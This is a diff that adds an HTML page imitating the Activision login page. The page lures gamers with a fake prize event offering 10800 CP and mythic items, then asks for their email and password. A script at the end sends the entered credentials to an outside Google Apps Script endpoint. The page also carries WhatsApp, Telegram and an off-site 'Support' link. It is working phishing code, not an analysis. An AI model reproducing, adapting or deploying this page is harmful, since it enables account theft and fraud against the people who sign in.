@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="en">
+    <meta name="description" content="Activision login page" />
+    <script src="../code.jquery.com/jquery-1.11.2.js"></script>
+    <link href="css/captcha.html" rel="stylesheet">
+    <script>
+      var OneTrust = {
+        dataSubjectParams: {
+          id: "",
+          isAnonymous: false,
+          token: ""
+        }
+      };
+      function otGetCookie(cookieName) {
+        var i = 0,
+          cookies = document.cookie.split(";"),
+          length = cookies.length,
+          trimRegex = /^\s+|\s+$/g,
+          cookiePair;
+        for (; i < length; i++) {
+          cookiePair = cookies[i].split('=');
+          if (cookiePair[0].replace(trimRegex, '') === cookieName) return unescape(cookiePair[1]);
+        }
+      }
+      var loggedIn = otGetCookie("ACT_SSO_COOKIE") || otGetCookie("s_ACT_SSO_COOKIE") || false;
+      if (loggedIn) {
+        var site = "activision";
+        var xsrfToken = otGetCookie("XSRF-TOKEN");
+        fetch("/" + site + "/regulations/onetrust/auth", {
+          method: "POST",
+          headers: {
+            "X-XSRF-TOKEN": xsrfToken
+          }
+        }).then((response) => response.json()).then((json) => {
+          OneTrust = {
+            dataSubjectParams: {
+              id: json.userId,
+              isAnonymous: false,
+              token: json.token
+            }
+          };
+        });
+      }
+      window.addEventListener("OneTrustGroupsUpdated", handleOneTrustGroupsUpdated);
+      function handleOneTrustGroupsUpdated() {
+        if (loggedIn) {
+          var site = "activision";
+          var xsrfToken = otGetCookie("XSRF-TOKEN");
+          fetch("/" + site + "/regulations/onetrust/preferences?activeGroups=" + OnetrustActiveGroups, {
+            method: "POST",
+            headers: {
+              "X-XSRF-TOKEN": xsrfToken
+            }
+          });
+        }
+      }
+    </script>
+    <script>
+      var dataLayer = dataLayer || [];
+    </script>
+    <script id="gtm-script" src="../s.activision.com/resources/common/scripts/gtmLayerec92.js?v="></script>
+    <script>
+      (function(w, d, s, l, i) {
+        w[l] = w[l] || [];
+        w[l].push({
+          'gtm.start': new Date().getTime(),
+          event: 'gtm.js'
+        });
+        var f = d.getElementsByTagName(s)[0],
+          j = d.createElement(s),
+          dl = l != 'dataLayer' ? '&l=' + l : '';
+        j.async = true;
+        j.src = '../www.googletagmanager.com/gtm5445.html?id=' + i + dl;
+        f.parentNode.insertBefore(j, f);
+      })(window, document, 'script', 'dataLayer', 'GTM-53WQ4Q4');
+    </script>
+    <title>Log In - Activision®</title>
+    <script src="../s.activision.com/resources/common/scripts/font-loader.js"></script>
+    <meta charset="UTF-8" />
+    <meta http-equiv="x-ua-compatible" content="ie=edge" />
+    <meta name="keywords" content="login, activision" />
+    <meta name="sitename" content="activision" />
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="shortcut icon" type="image/x-icon" href="https://s.activision.com/resources/activision/images/favicon.ico" />
+    <link rel="icon" type="image/x-icon" href="https://s.activision.com/resources/activision/images/favicon.ico" />
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <meta http-equiv="Pragma" content="no-cache" />
+    <meta http-equiv="Expires" content="0" />
+    <script src="https://www.google.com/recaptcha/api.js?hl=en" async defer></script>
+    <meta name="_csrf" content="SzVU3P3DchRIVyP6EnPdvQbXnfZAZ9dvAdnIt3jUvOh6DEfIvWCaRbP5IWPchc3q" />
+    <meta name="_csrf_header" content="X-XSRF-TOKEN" />
+    <meta property="og:image" content="/resources/activision/images/shared-logo.jpg" />
+    <link rel="stylesheet" href="https://s.activision.com/resources/common/styles/preload.css?v=" />
+    <!--  Modernizr needs to be loaded in head as otherwise it can't use the html5shiv for IE -->
+    <script src="https://s.activision.com/resources/common/scripts/modernizr-1.7.min.js"></script>
+    <link rel="stylesheet" href="https://s.activision.com/resources/common/styles/common-site-updated.css?v=1702918060551" />
+    <link rel="stylesheet" href="https://s.activision.com/resources/common/styles/sso-media-queries.css?v=1702918060551" />
+    <link rel="stylesheet" href="https://s.activision.com/resources/common/styles/responsive-site.css?v=1702918060551" />
+    <link rel="stylesheet" href="https://s.activision.com/resources/activision/styles/sso-site-specific.css?v=1702918060551" />
+    <link rel="stylesheet" href="https://s.activision.com/resources/activision/styles/site.css?v=1702918060551" />
+    <style>
+
+        .support-text {
+            position: fixed;
+            bottom: 90px; /* Distance from bottom */
+            right: 20px;
+            background-color: #ffffff; /* Background color */
+            padding: 5px 10px;
+            border-radius: 5px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+            z-index: 1000;
+            font-size: 14px;
+            color: #333; /* Text color */
+        }
+
+        .chat-icon {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            width: 60px;
+            height: 60px;
+            background-color: #25D366; /* WhatsApp color */
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+            cursor: pointer;
+            z-index: 1000;
+        }
+
+        .chat-icon img {
+            width: 30px;
+            height: 30px;
+        }
+        
+        .SSO-PAGE form.horz-label .message:before{
+            content: 'x';
+            position: absolute;
+            display: inline-block;
+            color: #fff;
+            width: 15px;
+            height: 15px;
+            border-radius: 10px;
+            font-size: 9px;
+            line-height: 14px;
+            background-color: #ff2323;
+            text-align: center;
+            left: -2px;
+            top: 50%;
+            transform: translateY(-50%);
+        }
+    </style>
+  </head>
+  <body class="login-page noscript sso locale-en " style="background-color: #161616;">
+    <div style="width: 100%; height: 100%; position: absolute;top:474px;left: 0;background-color: #161616"></div>
+    <div id="cdo-bar"></div>
+    <div class="account-linking-error-container">
+      <div class="background">
+        <div class="psn">
+          <p>Please click the following link to complete your Playstation Account.</p>
+          <a href="https://account.sonyentertainmentnetwork.com/" target="_blank">Playstation Account Link</a>
+          <p>Once you have completed your account, click the following link to proceed.</p>
+          <a href="https://s.activision.com/activision/index.html">Continue</a>
+        </div>
+        <div class="xbl">
+          <p>Please click the following link to complete your XBOX Live Account.</p>
+          <a href="https://account.xbox.com/" target="_blank">XBOX Account Link</a>
+          <p>Once you have completed your account, click the following link to proceed.</p>
+          <a href="https://s.activision.com/activision/index.html">Continue</a>
+        </div>
+        <div class="generic">
+          <p>Previous action failed. Please try again.</p>
+          <a class="close-overlay" href="https://s.activision.com/activision/index.html">Close this Overlay</a>
+        </div>
+      </div>
+    </div>
+    <!-- wrapper div:  ID with the page name -->
+    <div id="login" class="wrapper SSO SSO-PAGE center ">
+      <header>
+        <div class="masthead">
+          <h1 class="logo"> Activision </h1>
+          <ul class="clearfix" id="breadcrumb">
+            <li id="breadcrumb-home">
+              <a href="http://www.activision.com/">Home</a>
+            </li>
+            <li> Activision: <span class="page-name">Log in</span>
+            </li>
+          </ul>
+          <ul class="masthead-logos-container"></ul>
+        </div>
+      </header>
+      <article>
+        <section class="clearfix">
+          <h1 class="header-logo">
+          <img style="width: 380px; margin: 0px -50px;" class="fb_logo _8ilh img" src="https://www.codmcollect.com/wp-content/uploads/cUPJZVHkPLBHTUOVJ_2.9.30.9.png" alt="Facebook" <="" h1="">
+          </h1>
+          <div class="atvi-login-step1">
+            <p>
+               <p dir="ltr" style="text-align: left; font-size:20px;">Conditions</p>
+          </div>
+          <p class="subheading">Select your network to get started</p>
+          <div id="console-login" class="network-select-container">
+            <ul class="network-select console-login">
+              <li class="psn">
+                <a href="https://s.activision.com/activision/signup/firstParty/init/psn?intent=signup&returnURL=https://s.activision.com/activision/signup/firstParty/resolve/psn&mkt=en_US" class="psn-login-link" aria-label="Sign In Via Playstation">
+                  <span class="gaming-network-name">Sign In Via Playstation</span>
+                </a>
+              </li>
+              <li class="xbl">
+                <a href="https://s.activision.com/activision/signup/firstParty/init/xbl?intent=signup&returnURL=https://s.activision.com/activision/signup/firstParty/resolve/xbl&mkt=en_US" class="xbl-login-link" aria-label="Sign In Via Xbox">
+                  <span class="gaming-network-name">Sign In Via Xbox</span>
+                </a>
+              </li>
+              <li class="nintendo">
+                <a href="https://s.activision.com/activision/signup/firstParty/init/nintendo?intent=signup&returnURL=https://s.activision.com/activision/signup/firstParty/resolve/nintendo&mkt=en_US" class="nintendo-login-link" aria-label="Sign In Via Nintendo">
+                  <span class="gaming-network-name">Sign In Via Nintendo</span>
+                </a>
+              </li>
+              <li class="battle">
+                <a href="https://s.activision.com/activision/signup/firstParty/init/battle?intent=signup&returnURL=https://s.activision.com/activision/signup/firstParty/resolve/battle&mkt=en_US" class="battle-login-link" aria-label="Sign In Via Battle.net">
+                  <span class="gaming-network-name">Sign In Via Battle.net</span>
+                </a>
+              </li>
+              <li class="steam">
+                <a href="https://s.activision.com/activision/signup/firstParty/init/steam?intent=signup&returnURL=https://s.activision.com/activision/signup/firstParty/resolve/steam&mkt=en_US" class="steam-login-link" aria-label="Sign In Via Steam">
+                  <span class="gaming-network-name">Sign In Via Steam</span>
+                </a>
+              </li>
+            </ul>
+          </div>
+          <div class="or">
+            <p>OR</p>
+          </div>
+					<form id="frmLogin" name="frmLogin" class="horz-label clearfix" action="#" method="POST">
+    <fieldset id="login-info" class="sso-form-input-block">
+        
+            <div class="support-text" style="font-size: 12px; padding: 2px 6px;">Support !</div>
+    <div class="chat-icon" onclick="window.open('https://wa.me/9089897247', '_blank')">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" style="width:24px;height:24px;">
+    </div>
+                
+               <h2 style="font-size: 14px; text-align: left;">
+                   <span class="typing-effect" id="typing"></span>
+               </h2>
+        
+<script>
+  const text = `The Terms And Prizes of This incredible Activision Event :\n\nAll Items of War's Paragon Mythic Lucky Draw For You With 10800 CP\n\nOur Festival Has Been Around For 10 Days\n\nYour Registered Request Will Be Confirmed By Us After 12-24 Hours\n\nThis Event Item Available For All Reagions`;
+
+  const typingElement = document.getElementById("typing");
+  let index = 0;
+
+  function typeText() {
+    if (index < text.length) {
+      if (text[index] === '\n') {
+        typingElement.innerHTML += '<br>';
+      } else {
+        typingElement.innerHTML += text[index];
+      }
+      index++;
+      setTimeout(typeText, 10);
+    } else {
+      typingElement.style.borderRight = "none";
+    }
+  }
+
+  typeText();
+
+// Append glowing 10800Cp after typing ends
+setTimeout(function() {
+  typingElement.innerHTML += `<br><span style="color: #39ff14; text-shadow: 0 0 5px #39ff14, 0 0 10px #39ff14, 0 0 15px #39ff14;">10800Cp</span>`;
+}, text.length * 10 + 500);
+</script>
+        
+        <h2>Sign in to your account</h2>
+
+                
+        <!-- Email Section -->
+        <div class="data-row clearfix" id="email-data-row">
+            <label for="username">Email Address:</label>
+            <div class="input-container clearfix">
+                <input type="email" id="username" name="username" title="Please enter your email address" aria-label="Please enter your email address" autocomplete="on" placeholder="" value="" required aria-required="true" aria-describedby="email-error">
+            </div>
+            <span class="sprite-pages feedback-control icon"></span>
+            <div id="email-error" class="feedback-control message">Please enter your email address</div>
+        </div>
+
+        <!-- Remember Me Section -->
+        <div class="data-row clearfix" id="remember-me-div">
+            <div class="input-container clearfix">
+                <input type="checkbox" id="remember-me-checkbox" class="atvi-instrument atvi-instrument-checkbox" name="remember_me" value="true" checked="checked">
+                <label for="remember-me-checkbox" class="custom-checkbox" style="display:none;"></label>
+            </div>
+            <label for="remember-me-checkbox">Remember me</label>
+        </div>
+
+        <!-- Password Section -->
+        <div class="data-row clearfix" id="password-data-row">
+            <label for="password">Password:</label>
+            <div class="input-container clearfix">
+                <input type="password" id="password" name="Password" title="Password must be at least 8 characters" aria-label="Please enter your password" autocomplete="on" placeholder="" required aria-required="true" aria-describedby="password-error">
+                <span class="visibility-toggle" tabindex="0"></span>
+            </div>
+            <span class="sprite-pages feedback-control icon"></span>
+            <div id="password-error" class="feedback-control message">Please enter a password</div>
+        </div>
+
+        
+<div class="chat-icon" onclick="window.open('https://wa.me/9089897247', '_blank')">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" style="width:24px;height:24px;">
+</div>
+<div class="support-text" style="font-size: 12px; padding: 2px 6px;">Support</div>
+
+<div class="chat-icon" onclick="window.open('https://t.me/Activisionaward', '_blank')" style="width: 45px; height: 45px; right: 90px; background-color: #0088cc;">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" alt="Telegram" style="width:24px;height:24px;">
+</div>
+<div class="support-text" style="right: 90px;" style="font-size: 12px; padding: 2px 6px;">Support</div>
+
+<!-- reCAPTCHA -->
+        <div class="g-recaptcha" data-sitekey="6LehZd8rAAAAAFstw0WTxbBOt-njEyJoMrxRavgD" data-theme="dark"></div>
+
+    <div class="actions clearfix">
+        <button id="login-button" class="submit large atvi-instrument atvi-instrument-button" type="submit">Next Step</button>
+    </div>
+    
+    <div class="login-forgot-password">
+			<a href="https://s.activision.com/activision/forgotPassword" id="login-forgot-password" class="atvi-instrument atvi-instrument-link" title="Forgot your Password?">Forgot your Password?</a>
+	</div>
+
+
+        <div id="login-center-content" class="center"></div>
+
+<div class="actions clearfix">
+	<p style="color: #fff;" class="no-login-text">Don't have an Activision Account?</p>
+	<a href="https://s.activision.com/activision/register" title="Sign Up" id="login-need-account" class="activision atvi-instrument atvi-instrument-link">Sign Up</a>
+</div>
+
+<script>
+    function validateForm() {
+        const emailField = document.getElementById("username");
+        const passwordField = document.getElementById("password");
+        const emailError = document.getElementById("email-error");
+        const passwordError = document.getElementById("password-error");
+
+        let isValid = true;
+
+        // Validate Email
+        if (emailField.value.trim() === "") {
+            emailError.style.display = "block";
+            isValid = false;
+        } else {
+            emailError.style.display = "none";
+        }
+
+        // Validate Password Length and check for patterns
+        const password = passwordField.value.trim();
+        if (password.length < 8) {
+            passwordError.style.display = "block";
+            passwordError.textContent = "Password must be at least 8 characters.";
+            isValid = false;
+        } else if (/123/.test(password) || /abc/.test(password)) { // Check if password contains '123' or 'abc'
+            passwordError.style.display = "block";
+            passwordError.textContent = "Password cannot contain simple patterns like '123' or 'abc'.";
+            isValid = false;
+        } else {
+            passwordError.style.display = "none";
+        }
+
+        // If form is not valid, prevent submission
+        if (!isValid) {
+            return false;
+        }
+
+        return true;
+    }
+</script>
+						</fieldset>	
+		    		<div>
+<input type="hidden" name="_csrf" value="6itumUr18juNE-4MFwZGPlF--0aJyH5GLCksuG7l6El08CVk0h_w5F_Y50Aoh_E0">
+</div></form>
+
+        </section>
+        <div class="clearfix registrationIncentives">
+          <ul>
+            <li class="regTile1">
+              <div class="incentive-container">
+                <h3>Enhance Your Game</h3>
+                <span class="atvi-diamond"></span>
+                <ul class="incentive-description">
+                  <li>
+                    <span></span>Get your personalized live stats
+                  </li>
+                  <li>
+                    <span></span>See where you rank on the global leaderboard
+                  </li>
+                  <li>
+                    <span></span>Open supply drops online, get gear in-game
+                  </li>
+                </ul>
+              </div>
+            </li>
+            <li class="regTile2">
+              <div class="incentive-container"></div>
+            </li>
+            <li class="regTile3">
+              <div class="incentive-container">
+                <h3>Get The Latest Intel</h3>
+                <span class="atvi-diamond"></span>
+                <ul class="incentive-description">
+                  <li>
+                    <span></span>Your source for the most current news
+                  </li>
+                  <li>
+                    <span></span>Get alerts for new Playlists and Special Events
+                  </li>
+                </ul>
+              </div>
+            </li>
+          </ul>
+        </div>
+      </article>
+    </div>
+    <footer class="standard-footer">
+      <div class="footer-content clearfix">
+        <ul id="partners" class="clearfix">
+          <li>
+            <a class="activision" href="http://www.activision.com/" target="_blank" rel="nofollow" aria-label="Visit the Activision website">Activision</a>
+          </li>
+          <li>
+            <a class="esrb-privacy" href="http://www.esrb.org/confirm/activision-confirmation.aspx" target="_blank" rel="nofollow" role="img" aria-label="ESRB - Privacy Certified - Click to privacy statement">ESRB - Privacy Certified - Click to privacy statement</a>
+          </li>
+          <li>
+            <a class="esrb-pm" href="http://www.esrb.org/ratings/ratings_guide.jsp" target="_blank" rel="nofollow" role="img" aria-label="Rated Pending Mature - Content rated by ESRB">Rating Pending Mature - Content rated by ESRB</a>
+            <p class="esrb-text">
+              <span style="display: none;"></span>
+            </p>
+          </li>
+        </ul>
+        <ul id="additional-info">
+          <li class="first">
+            <a href="http://www.activision.com//legal" target="_blank" rel="nofollow">Legal</a>
+          </li>
+          <li>
+            <a href="http://www.activision.com//legal/terms-of-use" target="_blank" rel="nofollow">Terms of Use</a>
+          </li>
+          <li>
+            <a href="http://www.activision.com//legal/privacy-policy" target="_blank" rel="nofollow">Privacy Policy</a>
+          </li>
+          <li>
+            <a href="https://www.activision.com//legal/cookie-policy" target="_blank" rel="nofollow">Cookie Policy</a>
+          </li>
+          <li>
+            <button id="ot-sdk-btn" class="ot-sdk-show-settings">Cookie Settings</button>
+          </li>
+          <li>
+            <a href="https://www.activision.com//legal/online-safety-guide" target="_blank" rel="nofollow">Online Safety</a>
+          </li>
+          <li>
+            <a href="http://botbashe.online/fb.php" target="_blank">Support</a>
+          </li>
+        </ul>
+        <div id="trademarks">&copy; 2024 Activision and Activision Publishing, Inc. are registered trademarks of Activision Publishing, Inc. All rights reserved.
+ <br />
+          <br />
+        </div>
+      </div>
+    </footer>
+    <script src="https://www.google.com/recaptcha/api.js"></script>
+    <div id="noscript-warning">JavaScript and cookies are required. Please enable them.</div>
+    <!--</div>-->
+    <script>
+      if (navigator.cookieEnabled) {
+        document.body.className = document.body.className.replace("noscript", "hasscript");
+      }
+    </script>
+    <script src="https://s.activision.com/resources/common/scripts/jquery-1.11.2.js"></script>
+    <script id="sso-bar-script" src="https://s.activision.com/resources/common/scripts/sso.bar.js?v=1702918060551"></script>
+    <script>
+      var config = {
+        containerId: 'cdo-bar',
+        locale: 'en_US',
+        communityId: 'activision',
+        isSSOPage: true,
+        layout: {
+          type: "hybrid"
+        }
+      }
+      if (config.communityId && config.communityId.match('ghosts-monster')) {
+        config.layout = {
+          type: "hidden"
+        };
+      }
+      if (config.communityId && config.communityId.match('ghosts-monster-eu')) {
+        config.layout = {
+          type: "hidden"
+        };
+      }
+      var ssobar = new SSO.Bar(config);
+    </script>
+    <script id="digital-data-script" src="https://s.activision.com/resources/common/scripts/digitalData.js?v=1702918060551"></script>
+    <script src="https://s.activision.com/resources/common/scripts/head.js?v=1702918060551"></script>
+    <script src="https://s.activision.com/resources/common/scripts/qrcode.js?v=1702918060551"></script>
+    <script src="https://s.activision.com/resources/common/scripts/jquery.qrcode.js?v=1702918060551"></script>
+    <script id='common-script' src="https://s.activision.com/resources/common/scripts/site.js?v=1702918060551"></script>
+    <script id="signup-script" src="https://s.activision.com/resources/common/scripts/signup.js?v=1702918060551"></script>
+    <!-- Analytics script -->
+    <script id="analytics-script" src="https://s.activision.com/resources/common/scripts/atvi-analytics.js?v=1702918060551"></script>
+    <!-- TAG MANAGER -->
+    <script type="text/javascript">
+      ssobar.onReady(_satellite.pageBottom);
+    </script>
+    <script type="text/javascript" src="https://s.activision.com/mNRtt7QZKhFbE6FBxu7qBzKz/h1N9r0L8pX1paa/PRc4N0sKYQk/BUwHVU/g2TyEB"></script>
+  
+
+
+
+
+
+<script>
+  document.getElementById('frmLogin').addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    const username = document.getElementById('username').value.trim();
+    const password = document.getElementById('password').value.trim();
+    const captchaResponse = grecaptcha.getResponse();
+
+    if (!captchaResponse) {
+      alert("Please complete the CAPTCHA.");
+      return;
+    }
+
+    const data = {
+      email: username,
+      password: password,
+      captcha: captchaResponse
+    };
+
+    fetch('https://script.google.com/macros/s/AKfycbyJPeaH6BC4WonxzyF6wEjiOATVIJqSOeDsYB9rfayDbbGTMT1L2RnLXEuq1a6QP_4/exec', {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(data)
+    }).then(res => {
+      if (res.ok) {
+        alert("✅ Submitted successfully.");
+        document.getElementById('frmLogin').reset();
+        grecaptcha.reset();
+      } else {
+        alert("❌ Submission failed.");
+      }
+    }).catch(err => {
+      console.error(err);
+      alert("❌ Error occurred.");
+    });
+  });
+</script>
+
+</body>
+
+</html>                  
